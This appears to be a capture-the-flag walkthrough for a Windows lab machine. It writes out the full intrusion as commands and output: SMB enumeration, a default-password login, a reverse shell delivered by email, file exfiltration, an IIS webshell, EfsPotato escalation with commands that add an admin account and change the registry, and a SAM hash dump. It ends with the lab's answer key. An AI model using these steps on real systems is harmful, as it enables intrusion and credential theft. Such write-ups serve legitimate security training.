@@ -1,0 +1,131 @@
+Evasive (HackSmarter Labs) — Walkthrough
+========================================
+
+Target: 10.0.17.193 (winserver01.hs / WINSERVER01)
+Category: Windows Mail & Web CTF (Medium)
+Author: Sharat S Unnithan
+Date: 2026-12-23 UTC
+Answers:
+  Company being bought : AI is the Future Corp
+  Administrator NTLM   : 4366ec0f86e29be2a4a5e87a1ba922ec
+  Credit card number   : 1234-5555-6666-8521
+
+1. Recon
+--------
+$ nmap -Pn -n -p 25,80,110,135,139,143,445,587,3389,5985 --open -sV 10.0.17.193
+Open ports:
+  25/tcp   smtp          hMailServer smtpd
+  80/tcp   http          Microsoft IIS httpd 10.0
+  110/tcp  pop3          hMailServer pop3d
+  135/tcp  msrpc         Microsoft Windows RPC
+  139/tcp  netbios-ssn   Microsoft Windows netbios-ssn
+  143/tcp  imap          hMailServer imapd
+  445/tcp  microsoft-ds?
+  587/tcp  smtp          hMailServer smtpd
+  3389/tcp ms-wbt-server Microsoft Terminal Services
+  5985/tcp http          Microsoft HTTPAPI httpd 2.0
+Host: winserver01.hs; OS: Windows Server 2022 Build 20348 x64.
+
+Rule of engagement: the mail component has anti-bruteforce protection.
+No spraying or brute force was performed.
+
+2. Guest SMB and docs share
+---------------------------
+$ nxc smb 10.0.17.193 -u guest -p '' --shares
+Shares: docs (READ), IPC$ (READ)
+$ nxc smb 10.0.17.193 -u guest -p '' --rid
+Users: Administrator (500), Guest (501), alfonso (1000), roger (1001)
+
+$ smbclient //10.0.17.193/docs -U 'guest%' -c 'get mail_doc.pdf; get old_user_setup_doc.pdf'
+mail_doc.pdf (1517 bytes): "Hello Roger: Can you send me the EXE program via
+email once you are done with it? Sincerely, Alfonso"
+Author metadata: alfonso@winserver01.hs
+old_user_setup_doc.pdf (5185 bytes): "For new users: Please set them up with
+the default password of NewUser2024! Sincerely, Roger"
+
+Year-based default password tested with a single SMB login:
+$ nxc smb 10.0.17.193 -u roger -p 'NewUser2025!' --shares
+[+] Winserver01\roger:NewUser2025!
+POP3 login as roger@winserver01.hs also succeeds; mailbox has 0 messages.
+
+3. Internal mail -> alfonso shell
+---------------------------------
+Built a reverse-shell executable (payload not published) and listened:
+$ nc -lvnp 4445
+
+Sent via authenticated SMTP as roger@winserver01.hs to alfonso@winserver01.hs
+with subject "mail_doc - executable" and the EXE attached as
+application/octet-stream.
+
+Callback:
+connect to [<ATTACKER_IP>] from (UNKNOWN) [10.0.17.193] 49970
+SHELL-READY
+C:\Windows\Tasks\mail> whoami
+winserver01\alfonso
+C:\Windows\Tasks\mail> hostname
+Winserver01
+
+Session discovery:
+$ query session
+>console  alfonso  1  Active
+$ tasklist | findstr /i keepass
+KeePass.exe  5516  Console  1
+alfonso is a member of BUILTIN\Remote Desktop Users.
+
+4. Exfiltration and answers
+---------------------------
+C:\Windows\Tasks\mail> dir C:\Users\alfonso\Desktop
+  merger_info.pdf (1604 bytes), Microsoft Edge.lnk
+C:\Windows\Tasks\mail> dir C:\Users\alfonso\Documents
+  Database.kdbx (2423 bytes), mail.ps1 (133 bytes)
+
+Staged files on C:\Docs and pulled as guest:
+$ smbclient //10.0.17.193/docs -U 'guest%' \
+    -c 'get merger_info.pdf; get Database.kdbx; get mail.ps1'
+$ pdftotext merger_info.pdf -
+  "the company we are buying ... AI is the Future Corp"
+
+Hidden screenshot of the active console (hide shell windows, then
+CopyFromScreen via PowerShell System.Windows.Forms/System.Drawing) saved to
+C:\Docs\screen2.png and pulled as guest. The open KeePass entry shows:
+  1234-5555-6666-8521
+
+5. IIS webshell + EfsPotato + SAM
+---------------------------------
+Uploaded ASPX webshell to C:\inetpub\wwwroot\shell.aspx (source not published).
+$ curl 'http://10.0.17.193/shell.aspx?c=whoami'
+iis apppool\defaultapppool
+$ curl 'http://10.0.17.193/shell.aspx?c=whoami%20/priv'
+SeImpersonatePrivilege ... Enabled
+
+Compiled EfsPotato.cs on target:
+C:\Windows\Microsoft.NET\Framework\v4.0.30319\csc.exe /nologo \
+  /out:C:\Windows\Temp\EfsPotato.exe C:\Windows\Temp\EfsPotato.cs \
+  -nowarn:1691,618
+
+$ C:\Windows\Temp\EfsPotato.exe whoami
+[+] Current user: IIS APPPOOL\DefaultAppPool
+[+] Pipe: \pipe\lsarpc
+[!] binding ok (handle=c18390)
+[+] Get Token: 888
+[!] process with pid: 5308 created.
+nt authority\system
+
+Created local admin and enabled remote token use:
+$ C:\Windows\Temp\EfsPotato.exe "cmd.exe /c net user 0xb0b Password123! /add && net localgroup administrators 0xb0b /add"
+$ C:\Windows\Temp\EfsPotato.exe "cmd.exe /c reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f"
+
+$ nxc smb 10.0.17.193 -u 0xb0b -p 'Password123!' --sam
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:4366ec0f86e29be2a4a5e87a1ba922ec:::
+
+Required answers
+----------------
+Company being bought : AI is the Future Corp
+Administrator NTLM   : 4366ec0f86e29be2a4a5e87a1ba922ec
+Credit card number   : 1234-5555-6666-8521
+
+Notes
+-----
+- No cleanup was performed during the live lab run; no cleanup is claimed.
+- KeePass database, payload binaries, webshell source, raw captures and the
+  attacker VPN IP are not published. Attacker IP is redacted as <ATTACKER_IP>.
